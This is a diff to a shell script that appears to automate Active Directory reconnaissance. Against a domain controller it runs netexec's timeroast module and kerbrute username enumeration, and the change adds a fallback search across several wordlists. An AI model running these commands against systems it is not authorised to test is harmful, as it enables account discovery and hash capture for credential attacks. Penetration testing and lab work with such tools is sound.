@@ -234,10 +234,14 @@ if [ -n "$DOMAIN" ] && [ -n "$DC_IP" ]; then
     run "nxc smb $DC_IP -M timeroast 2>&1 | head -30"
 
     section "[KERBRUTE] no-preauth users (free hash)"
-    if command -v kerbrute >/dev/null 2>&1 && [ -f /usr/share/seclists/Usernames/jsmith.txt ]; then
-      run "kerbrute userenum --dc $DC_IP -d $DOMAIN /usr/share/seclists/Usernames/jsmith.txt 2>&1 | head -50"
+    USERLIST=""
+    for f in /usr/share/seclists/Usernames/jsmith.txt /usr/share/spray/name-lists/statistically-likely-usernames/jsmith.txt /usr/share/seclists/Usernames/xato-net-10-million-usernames-dup.txt; do
+      [ -f "$f" ] && { USERLIST=$f; break; }
+    done
+    if command -v kerbrute >/dev/null 2>&1 && [ -n "$USERLIST" ]; then
+      run "kerbrute userenum --dc $DC_IP -d $DOMAIN $USERLIST 2>&1 | head -50"
     else
-      echo "(kerbrute or seclists/Usernames/jsmith.txt missing)"
+      echo "(kerbrute or a username list is missing)"
     fi
 
     section "[DNS] SRV records (services in domain)"
